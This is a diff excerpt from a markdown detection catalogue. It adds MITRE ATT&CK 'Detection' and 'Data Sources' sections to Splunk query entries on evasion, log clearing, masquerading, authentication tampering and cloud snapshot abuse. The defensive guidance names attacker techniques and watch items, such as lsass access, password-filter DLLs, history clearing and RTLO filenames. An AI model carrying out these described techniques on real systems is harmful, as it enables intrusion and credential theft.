+>> Depending on the types of host information collected, an analyst may be able to detect the event that triggered a process to stop or connection to be blocked. For example, Sysmon will log when its configuration state has changed (Event ID 16) and Windows Management Instrumentation (WMI) may be used to subscribe ETW providers that log any provider removal from a specific trace session. (Citation: Medium Event Tracing Tampering 2018) To detect changes in ETW you can also monitor the registry key which contains configurations for all ETW event providers: <code>HKLM\SYSTEM\CurrentControlSet\Control\WMI\Autologger\AUTOLOGGER_NAME\{PROVIDER_GUID}</code>
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Command: Command Execution
+>>-  Process: Process Creation
+>>-  Sensor Health: Host Status
+>>-  Windows Registry: Windows Registry Key Modification
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -1647,6 +2733,22 @@ Adversaries may also impair routine operations that contribute to defensive hygi
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> Monitor Registry modification and additions for services that may start on safe mode. For example, a program can be forced to start on safe mode boot by adding a <code>\*</code> in front of the "Startup" value name: <code>HKLM\Software\Microsoft\Windows\CurrentVersion\Run\["\*Startup"="{Path}"]</code> or by adding a key to <code>HKLM\SYSTEM\CurrentControlSet\Control\SafeBoot\Minimal</code>.(Citation: BleepingComputer REvil 2021)(Citation: Sophos Snatch Ransomware 2019)
+>> 
+>> Monitor execution of processes and commands associated with making configuration changes to boot settings, such as <code>bcdedit.exe</code> and <code>bootcfg.exe</code>.(Citation: Microsoft bcdedit 2021)(Citation: Microsoft Bootcfg)(Citation: Sophos Snatch Ransomware 2019)
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Command: Command Execution
+>>-  Process: Process Creation
+>>-  Windows Registry: Windows Registry Key Creation
+>>-  Windows Registry: Windows Registry Key Modification
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -1670,6 +2772,18 @@ Adversaries may also impair routine operations that contribute to defensive hygi
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> None
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Process: Process Creation
+>>-  Sensor Health: Host Status
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -1699,6 +2813,17 @@ There is the potential for multiple victims in campaigns involving impersonation
 
 </details>
 
+<details><summary>Detection</summary>
+
+None
+
+</details>
+
+<details><summary>Data Sources</summary>
+
+- Application Log: Application Log Content
+</details>
+
 <details><summary>SPL</summary>
 
 ```spl
@@ -1718,6 +2843,30 @@ Adversaries may delete or modify artifacts generated within systems to remove ev
 
 Removal of these indicators may interfere with event collection, reporting, or other processes used to detect intrusion activity. This may compromise the integrity of security solutions by causing notable events to go unreported. This activity may also impede forensic analysis and incident response, due to lack of sufficient data to determine what occurred.
 
+</details>
+
+<details><summary>Detection</summary>
+
+File system monitoring may be used to detect improper deletion or modification of indicator files.  Events not stored on the file system may require different detection mechanisms.
+
+</details>
+
+<details><summary>Data Sources</summary>
+
+- Application Log: Application Log Content
+-  Command: Command Execution
+-  File: File Deletion
+-  File: File Metadata
+-  File: File Modification
+-  Firewall: Firewall Rule Modification
+-  Network Traffic: Network Traffic Content
+-  Process: OS API Execution
+-  Process: Process Creation
+-  Scheduled Job: Scheduled Job Modification
+-  User Account: User Account Authentication
+-  User Account: User Account Deletion
+-  Windows Registry: Windows Registry Key Deletion
+-  Windows Registry: Windows Registry Key Modification
 </details>
 
 <details><summary>SPL</summary>
@@ -1747,6 +2896,23 @@ Removal of these indicators may interfere with event collection, reporting, or o
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> User authentication, especially via remote terminal services like SSH, without new entries in that user's <code>~/.bash_history</code> is suspicious. Additionally, the removal/clearing of the <code>~/.bash_history</code> file can be an indicator of suspicious activity.
+>> 
+>> Monitor for suspicious modifications or deletion of <code>ConsoleHost_history.txt</code> and use of the <code>Clear-History</code> command.
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Command: Command Execution
+>>-  File: File Deletion
+>>-  File: File Modification
+>>-  Process: Process Creation
+>>-  User Account: User Account Authentication
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -1774,6 +2940,19 @@ Removal of these indicators may interfere with event collection, reporting, or o
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> File system monitoring may be used to detect improper deletion or modification of indicator files. Also monitor for suspicious processes interacting with log files.
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Command: Command Execution
+>>-  File: File Deletion
+>>-  File: File Modification
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -1797,6 +2976,21 @@ Removal of these indicators may interfere with event collection, reporting, or o
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> None
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Application Log: Application Log Content
+>>-  Command: Command Execution
+>>-  File: File Deletion
+>>-  File: File Modification
+>>-  Process: Process Creation
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -1826,6 +3020,21 @@ Removal of these indicators may interfere with event collection, reporting, or o
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> None
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Command: Command Execution
+>>-  File: File Modification
+>>-  Firewall: Firewall Rule Modification
+>>-  Process: Process Creation
+>>-  Windows Registry: Windows Registry Key Modification
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -1847,6 +3056,24 @@ Removal of these indicators may interfere with event collection, reporting, or o
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> None
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Command: Command Execution
+>>-  File: File Deletion
+>>-  File: File Modification
+>>-  Process: Process Creation
+>>-  Scheduled Job: Scheduled Job Modification
+>>-  User Account: User Account Deletion
+>>-  Windows Registry: Windows Registry Key Deletion
+>>-  Windows Registry: Windows Registry Key Modification
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -1877,6 +3104,20 @@ Removal of these indicators may interfere with event collection, reporting, or o
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> Deleting Windows event logs (via native binaries (Citation: Microsoft wevtutil Oct 2017), API functions (Citation: Microsoft EventLog.Clear), or [PowerShell](https://attack.mitre.org/techniques/T1059/001) (Citation: Microsoft Clear-EventLog)) may also generate an alterable event (Event ID 1102: "The audit log was cleared").
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Command: Command Execution
+>>-  File: File Deletion
+>>-  Process: OS API Execution
+>>-  Process: Process Creation
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -1898,6 +3139,18 @@ Removal of these indicators may interfere with event collection, reporting, or o
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> It may be uncommon for events related to benign command-line functions such as DEL or third-party utilities or tools to be found in an environment, depending on the user base and how systems are typically used. Monitoring for command-line deletion functions to correlate with binaries or other files that an adversary may drop and remove may lead to detection of malicious activity. Another good practice is monitoring for known deletion and secure deletion tools that are not already on systems within an enterprise network that an adversary could introduce. Some monitoring tools may collect command-line arguments, but may not capture DEL commands since DEL is a native function within cmd.exe.
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Command: Command Execution
+>>-  File: File Deletion
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -1917,6 +3170,20 @@ Removal of these indicators may interfere with event collection, reporting, or o
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> Network share connections may be common depending on how an network environment is used. Monitor command-line invocation of <code>net use</code> commands associated with establishing and removing remote shares over SMB, including following best practices for detection of [Windows Admin Shares](https://attack.mitre.org/techniques/T1077). SMB traffic between systems may also be captured and decoded to look for related network share session and file transfer activity. Windows authentication logs are also useful in determining when authenticated network shares are established and by which account, and can be used to correlate network share activity to other events to investigate potentially malicious activity.
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Command: Command Execution
+>>-  Network Traffic: Network Traffic Content
+>>-  Process: Process Creation
+>>-  User Account: User Account Authentication
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -1940,6 +3207,17 @@ Removal of these indicators may interfere with event collection, reporting, or o
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> None
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- File: File Modification
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -1969,6 +3247,20 @@ Removal of these indicators may interfere with event collection, reporting, or o
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> Forensic techniques exist to detect aspects of files that have had their timestamps modified. (Citation: WindowsIR Anti-Forensic Techniques) It may be possible to detect timestomping using file modification monitoring that collects information on file handle opens and can compare timestamp values.
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Command: Command Execution
+>>-  File: File Metadata
+>>-  File: File Modification
+>>-  Process: OS API Execution
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -1992,6 +3284,18 @@ Adversaries may abuse these features for [Defense Evasion](https://attack.mitre.
 
 </details>
 
+<details><summary>Detection</summary>
+
+Monitor and analyze logs from host-based detection mechanisms, such as Sysmon, for events such as process creations that include or are resulting from parameters associated with invoking programs/commands/files and/or spawning child processes/network connections. (Citation: RSA Forfiles Aug 2017)
+
+</details>
+
+<details><summary>Data Sources</summary>
+
+- Command: Command Execution
+-  Process: Process Creation
+</details>
+
 <details><summary>SPL</summary>
 
 ```spl
@@ -2011,6 +3315,32 @@ Adversaries may attempt to manipulate features of their artifacts to make them a
 
 Renaming abusable system utilities to evade security monitoring is also a form of [Masquerading](https://attack.mitre.org/techniques/T1036).(Citation: LOLBAS Main Site)
 
+</details>
+
+<details><summary>Detection</summary>
+
+Collect file hashes; file names that do not match their expected hash are suspect. Perform file monitoring; files with known names but in unusual locations are suspect. Likewise, files that are modified outside of an update or patch are suspect.
+
+If file names are mismatched between the file name on disk and that of the binary's PE metadata, this is a likely indicator that a binary was renamed after it was compiled. Collecting and comparing disk and resource filenames for binaries by looking to see if the InternalName, OriginalFilename, and/or ProductName match what is expected could provide useful leads, but may not always be indicative of malicious activity. (Citation: Elastic Masquerade Ball) Do not focus on the possible names a file could have, but instead on the command-line arguments that are known to be used and are distinct because it will have a better rate of detection.(Citation: Twitter ItsReallyNick Masquerading Update)
+
+Look for indications of common characters that may indicate an attempt to trick users into misidentifying the file type, such as a space as the last character of a file name or the right-to-left override characters"\u202E", "[U+202E]", and "%E2%80%AE”.
+
+</details>
+
+<details><summary>Data Sources</summary>
+
+- Command: Command Execution
+-  File: File Metadata
+-  File: File Modification
+-  Image: Image Metadata
+-  Process: OS API Execution
+-  Process: Process Creation
+-  Process: Process Metadata
+-  Scheduled Job: Scheduled Job Metadata
+-  Scheduled Job: Scheduled Job Modification
+-  Service: Service Creation
+-  Service: Service Metadata
+-  User Account: User Account Creation
 </details>
 
 <details><summary>SPL</summary>
@@ -2034,6 +3364,18 @@ Renaming abusable system utilities to evade security monitoring is also a form o
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> None
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Process: OS API Execution
+>>-  Process: Process Creation
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -2057,6 +3399,18 @@ Renaming abusable system utilities to evade security monitoring is also a form o
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> Monitor for files written to disk that contain two file extensions, particularly when the second is an executable.(Citation: Seqrite DoubleExtension)
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- File: File Creation
+>>-  File: File Metadata
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -2078,6 +3432,17 @@ Renaming abusable system utilities to evade security monitoring is also a form o
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> Collect and analyze signing certificate metadata and check signature validity on software that executes within the environment, look for invalid signatures as well as unusual certificate characteristics and outliers.
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- File: File Metadata
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -2101,6 +3466,17 @@ Renaming abusable system utilities to evade security monitoring is also a form o
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> None
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- User Account: User Account Creation
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -2126,6 +3502,18 @@ Renaming abusable system utilities to evade security monitoring is also a form o
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> None
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Command: Command Execution
+>>-  File: File Modification
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -2147,6 +3535,21 @@ Renaming abusable system utilities to evade security monitoring is also a form o
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> Look for changes to tasks and services that do not correlate with known software, patch cycles, etc. Suspicious program execution through scheduled tasks or services may show up as outlier processes that have not been seen before when compared against historical data. Monitor processes and command-line arguments for actions that could be taken to create tasks or services. Data and events should not be viewed in isolation, but as part of a chain of behavior that could lead to other activities, such as network connections made for Command and Control, learning details about the environment through Discovery, and Lateral Movement.
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Command: Command Execution
+>>-  Scheduled Job: Scheduled Job Metadata
+>>-  Scheduled Job: Scheduled Job Modification
+>>-  Service: Service Creation
+>>-  Service: Service Metadata
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -2168,6 +3571,24 @@ Renaming abusable system utilities to evade security monitoring is also a form o
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> Collect file hashes; file names that do not match their expected hash are suspect. Perform file monitoring; files with known names but in unusual locations are suspect. Likewise, files that are modified outside of an update or patch are suspect.
+>> 
+>> If file names are mismatched between the file name on disk and that of the binary's PE metadata, this is a likely indicator that a binary was renamed after it was compiled. Collecting and comparing disk and resource filenames for binaries by looking to see if the InternalName, OriginalFilename, and/or ProductName match what is expected could provide useful leads, but may not always be indicative of malicious activity. (Citation: Elastic Masquerade Ball) Do not focus on the possible names a file could have, but instead on the command-line arguments that are known to be used and are distinct because it will have a better rate of detection.(Citation: Twitter ItsReallyNick Masquerading Update)
+>> 
+>> In containerized environments, use image IDs and layer hashes to compare images instead of relying only on their names.(Citation: Docker Images) Monitor for the unexpected creation of new resources within your cluster in Kubernetes, especially those created by atypical users.
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- File: File Metadata
+>>-  Image: Image Metadata
+>>-  Process: Process Creation
+>>-  Process: Process Metadata
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -2189,6 +3610,17 @@ Renaming abusable system utilities to evade security monitoring is also a form o
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> None
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Process: Process Metadata
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -2208,6 +3640,20 @@ Renaming abusable system utilities to evade security monitoring is also a form o
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> If file names are mismatched between the file name on disk and that of the binary's PE metadata, this is a likely indicator that a binary was renamed after it was compiled. Collecting and comparing disk and resource filenames for binaries by looking to see if the InternalName, OriginalFilename, and/or ProductName match what is expected could provide useful leads, but may not always be indicative of malicious activity. (Citation: Elastic Masquerade Ball) Do not focus on the possible names a file could have, but instead on the command-line arguments that are known to be used and are distinct because it will have a better rate of detection.(Citation: Twitter ItsReallyNick Masquerading Update)
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Command: Command Execution
+>>-  File: File Metadata
+>>-  File: File Modification
+>>-  Process: Process Metadata
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -2229,6 +3675,17 @@ Renaming abusable system utilities to evade security monitoring is also a form o
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> Detection methods should include looking for common formats of RTLO characters within filenames such as <code>\u202E</code>, <code>[U+202E]</code>, and <code>%E2%80%AE</code>. Defenders should also check their analysis tools to ensure they do not interpret the RTLO character and instead print the true name of the file containing it.
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- File: File Metadata
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -2252,6 +3709,17 @@ Renaming abusable system utilities to evade security monitoring is also a form o
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> It's not common for spaces to be at the end of filenames, so this is something that can easily be checked with file monitoring. From the user's perspective though, this is very hard to notice from within the Finder.app or on the command-line in Terminal.app. Processes executed from binaries containing non-standard extensions in the filename are suspicious.
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- File: File Metadata
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -2275,6 +3743,42 @@ Adversaries may maliciously modify a part of this process to either reveal crede
 
 </details>
 
+<details><summary>Detection</summary>
+
+Monitor for new, unfamiliar DLL files written to a domain controller and/or local computer. Monitor for changes to Registry entries for password filters (ex: <code>HKEY_LOCAL_MACHINE\SYSTEM\CurrentControlSet\Control\Lsa\Notification Packages</code>) and correlate then investigate the DLL files these files reference. 
+
+Password filters will also show up as an autorun and loaded DLL in lsass.exe.(Citation: Clymb3r Function Hook Passwords Sept 2013)
+
+Monitor for calls to <code>OpenProcess</code> that can be used to manipulate lsass.exe running on a domain controller as well as for malicious modifications to functions exported from authentication-related system DLLs (such as cryptdll.dll and samsrv.dll).(Citation: Dell Skeleton) 
+
+Monitor PAM configuration and module paths (ex: <code>/etc/pam.d/</code>) for changes. Use system-integrity tools such as AIDE and monitoring tools such as auditd to monitor PAM files.
+
+Monitor for suspicious additions to the /Library/Security/SecurityAgentPlugins directory.(Citation: Xorrior Authorization Plugins)
+
+Configure robust, consistent account activity audit policies across the enterprise and with externally accessible services. (Citation: TechNet Audit Policy) Look for suspicious account behavior across systems that share accounts, either user, admin, or service accounts. Examples: one account logged into multiple systems simultaneously; multiple accounts logged into the same machine simultaneously; accounts logged in at odd times or outside of business hours. Activity may be from interactive login sessions or process ownership from accounts being used to execute binaries on a remote system as a particular account. Correlate other security systems with login information (e.g., a user has an active login session but has not entered the building or does not have VPN access).
+
+Monitor property changes in Group Policy that manage authentication mechanisms (i.e. [Group Policy Modification](https://attack.mitre.org/techniques/T1484/001)). The <code>Store passwords using reversible encryption</code> configuration should be set to Disabled. Additionally, monitor and/or block suspicious command/script execution of <code>-AllowReversiblePasswordEncryption $true</code>, <code>Set-ADUser</code> and <code>Set-ADAccountControl</code>. Finally, monitor Fine-Grained Password Policies and regularly audit user accounts and group settings.(Citation: dump_pwd_dcsync)
+
+
+</details>
+
+<details><summary>Data Sources</summary>
+
+- Active Directory: Active Directory Object Modification
+-  Application Log: Application Log Content
+-  Cloud Service: Cloud Service Modification
+-  File: File Creation
+-  File: File Modification
+-  Logon Session: Logon Session Creation
+-  Module: Module Load
+-  Process: OS API Execution
+-  Process: Process Access
+-  User Account: User Account Authentication
+-  User Account: User Account Modification
+-  Windows Registry: Windows Registry Key Creation
+-  Windows Registry: Windows Registry Key Modification
+</details>
+
 <details><summary>SPL</summary>
 
 ```spl
@@ -2296,6 +3800,18 @@ Adversaries may maliciously modify a part of this process to either reveal crede
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> None
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Active Directory: Active Directory Object Modification
+>>-  Cloud Service: Cloud Service Modification
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -2317,6 +3833,22 @@ Adversaries may maliciously modify a part of this process to either reveal crede
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> Monitor for calls to <code>OpenProcess</code> that can be used to manipulate lsass.exe running on a domain controller as well as for malicious modifications to functions exported from authentication-related system DLLs (such as cryptdll.dll and samsrv.dll).(Citation: Dell Skeleton)
+>> 
+>> Configure robust, consistent account activity audit policies across the enterprise and with externally accessible services.(Citation: TechNet Audit Policy) Look for suspicious account behavior across systems that share accounts, either user, admin, or service accounts. Examples: one account logged into multiple systems simultaneously; multiple accounts logged into the same machine simultaneously; accounts logged in at odd times or outside of business hours. Activity may be from interactive login sessions or process ownership from accounts being used to execute binaries on a remote system as a particular account. Correlate other security systems with login information (e.g. a user has an active login session but has not entered the building or does not have VPN access). 
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- File: File Modification
+>>-  Logon Session: Logon Session Creation
+>>-  Process: OS API Execution
+>>-  Process: Process Access
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -2348,6 +3880,20 @@ Adversaries may maliciously modify a part of this process to either reveal crede
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> None
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Application Log: Application Log Content
+>>-  File: File Modification
+>>-  Logon Session: Logon Session Creation
+>>-  Module: Module Load
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -2373,6 +3919,21 @@ Adversaries may maliciously modify a part of this process to either reveal crede
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> None
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Active Directory: Active Directory Object Modification
+>>-  Application Log: Application Log Content
+>>-  Logon Session: Logon Session Creation
+>>-  User Account: User Account Authentication
+>>-  User Account: User Account Modification
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -2394,6 +3955,19 @@ Adversaries may maliciously modify a part of this process to either reveal crede
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> Consider verifying the checksum of the operating system file and verifying the image of the operating system in memory.(Citation: Cisco IOS Software Integrity Assurance - Image File Verification)(Citation: Cisco IOS Software Integrity Assurance - Run-Time Memory Verification)
+>> 
+>> Detection of this behavior may be difficult, detection efforts may be focused on closely related adversary behaviors, such as [Modify System Image](https://attack.mitre.org/techniques/T1601).
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- File: File Modification
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -2417,6 +3991,20 @@ Adversaries may maliciously modify a part of this process to either reveal crede
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> None
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- File: File Creation
+>>-  Process: OS API Execution
+>>-  Windows Registry: Windows Registry Key Creation
+>>-  Windows Registry: Windows Registry Key Modification
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -2440,6 +4028,21 @@ Adversaries may maliciously modify a part of this process to either reveal crede
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> Monitor for new, unfamiliar DLL files written to a domain controller and/or local computer. Monitor for changes to Registry entries for password filters (ex: <code>HKEY_LOCAL_MACHINE\SYSTEM\CurrentControlSet\Control\Lsa\Notification Packages</code>) and correlate then investigate the DLL files these files reference.
+>> 
+>> Password filters will also show up as an autorun and loaded DLL in lsass.exe.(Citation: Clymb3r Function Hook Passwords Sept 2013)
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- File: File Creation
+>>-  Module: Module Load
+>>-  Windows Registry: Windows Registry Key Modification
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -2463,6 +4066,20 @@ Adversaries may maliciously modify a part of this process to either reveal crede
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> Monitor PAM configuration and module paths (ex: <code>/etc/pam.d/</code>) for changes. Use system-integrity tools such as AIDE and monitoring tools such as auditd to monitor PAM files.
+>> 
+>> Look for suspicious account behavior across systems that share accounts, either user, admin, or service accounts. Examples: one account logged into multiple systems simultaneously; multiple accounts logged into the same machine simultaneously; accounts logged in at odd times (ex: when the user is not present) or outside of business hours. Activity may be from interactive login sessions or process ownership from accounts being used to execute binaries on a remote system as a particular account. Correlate other security systems with login information (e.g., a user has an active login session but has not entered the building or does not have VPN access).
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- File: File Modification
+>>-  Logon Session: Logon Session Creation
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -2493,6 +4110,24 @@ Adversaries may maliciously modify a part of this process to either reveal crede
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> Monitor property changes in Group Policy: <code>Computer Configuration\Windows Settings\Security Settings\Account Policies\Password Policy\Store passwords using reversible encryption</code>. By default, the property should be set to Disabled.
+>> 
+>> Monitor command-line usage for <code>-AllowReversiblePasswordEncryption $true</code> or other actions that could be related to malicious tampering of user settings (i.e. [Group Policy Modification](https://attack.mitre.org/techniques/T1484/001)). Furthermore, consider monitoring and/or blocking suspicious execution of Active Directory PowerShell modules, such as <code>Set-ADUser</code> and <code>Set-ADAccountControl</code>, that change account configurations. 
+>> 
+>> Monitor Fine-Grained Password Policies and regularly audit user accounts and group settings.(Citation: dump_pwd_dcsync)
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Active Directory: Active Directory Object Modification
+>>-  Command: Command Execution
+>>-  Script: Script Execution
+>>-  User Account: User Account Metadata
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -2516,6 +4151,31 @@ Permissions gained from the modification of infrastructure components may bypass
 
 </details>
 
+<details><summary>Detection</summary>
+
+Establish centralized logging for the activity of cloud compute infrastructure components. Monitor for suspicious sequences of events, such as the creation of multiple snapshots within a short period of time or the mount of a snapshot to a new instance by a new or unexpected user. To reduce false positives, valid change management procedures could introduce a known identifier that is logged with the change (e.g., tag or header) if supported by the cloud provider, to help distinguish valid, expected actions from malicious ones.
+
+</details>
+
+<details><summary>Data Sources</summary>
+
+- Cloud Service: Cloud Service Metadata
+-  Instance: Instance Creation
+-  Instance: Instance Deletion
+-  Instance: Instance Metadata
+-  Instance: Instance Modification
+-  Instance: Instance Start
+-  Instance: Instance Stop
+-  Snapshot: Snapshot Creation
+-  Snapshot: Snapshot Deletion
+-  Snapshot: Snapshot Metadata
+-  Snapshot: Snapshot Modification
+-  Volume: Volume Creation
+-  Volume: Volume Deletion
+-  Volume: Volume Metadata
+-  Volume: Volume Modification
+</details>
+
 <details><summary>SPL</summary>
 
 ```spl
@@ -2535,6 +4195,20 @@ Permissions gained from the modification of infrastructure components may bypass
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> The creation of a new instance or VM is a common part of operations within many cloud environments. Events should then not be viewed in isolation, but as part of a chain of behavior that could lead to other activities. For example, the creation of an instance by a new user account or the unexpected creation of one or more snapshots followed by the creation of an instance may indicate suspicious activity.
+>> 
+>> In AWS, CloudTrail logs capture the creation of an instance in the <code>RunInstances</code> event, and in Azure the creation of a VM may be captured in Azure activity logs.(Citation: AWS CloudTrail Search)(Citation: Azure Activity Logs) Google's Admin Activity audit logs within their Cloud Audit logs can be used to detect the usage of <code>gcloud compute instances create</code> to create a VM.(Citation: Cloud Audit Logs)
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Instance: Instance Creation
+>>-  Instance: Instance Metadata
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -2556,6 +4230,24 @@ Permissions gained from the modification of infrastructure components may bypass
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> The creation of a snapshot is a common part of operations within many cloud environments. Events should then not be viewed in isolation, but as part of a chain of behavior that could lead to other activities such as the creation of one or more snapshots and the restoration of these snapshots by a new user account.
+>> 
+>> In AWS, CloudTrail logs capture the creation of snapshots and all API calls for AWS Backup as events. Using the information collected by CloudTrail, you can determine the request that was made, the IP address from which the request was made, which user made the request, when it was made, and additional details.(Citation: AWS Cloud Trail Backup API).
+>> 
+>> In Azure, the creation of a snapshot may be captured in Azure activity logs. Backup restoration events can also be detected through Azure Monitor Log Data by creating a custom alert for completed restore jobs.(Citation: Azure - Monitor Logs)
+>> 
+>> Google's Admin Activity audit logs within their Cloud Audit logs can be used to detect the usage of the <code>gcloud compute instances create</code> command to create a new VM disk from a snapshot.(Citation: Cloud Audit Logs) It is also possible to detect the usage of the GCP API with the <code>"sourceSnapshot":</code> parameter pointed to <code>"global/snapshots/[BOOT_SNAPSHOT_NAME]</code>.(Citation: GCP - Creating and Starting a VM)
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Snapshot: Snapshot Creation
+>>-  Snapshot: Snapshot Metadata
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -2577,6 +4269,20 @@ Permissions gained from the modification of infrastructure components may bypass
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
